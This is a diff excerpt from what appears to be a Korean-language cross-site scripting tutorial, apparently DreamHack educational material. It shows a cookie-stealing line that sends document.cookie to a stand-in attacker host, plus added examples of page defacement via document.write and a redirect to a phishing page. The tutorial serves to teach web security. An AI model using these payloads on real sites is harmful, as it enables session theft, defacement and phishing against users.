@@ -54,4 +54,22 @@ new Image().src = "http://hacker.dreamhack.io/?cookie=" + document.cookie;
 
 페이지 변조 공격 코드:
 ```javascript
+<script>
+// 이용자의 페이지 정보에 접근.
+document;
+// 이용자의 페이지에 데이터를 삽입.
+document.write("Hacked By DreamHack !");
+</script>
+```
 
+
+위치 이동 공격 코드:
+```javascript
+<script>
+// 이용자의 위치를 변경.
+// 피싱 공격 등으로 사용됨.
+location.href = "http://hacker.dreamhack.io/phishing"; 
+// 새 창 열기
+window.open("http://hacker.dreamhack.io/")
+</script>
+```
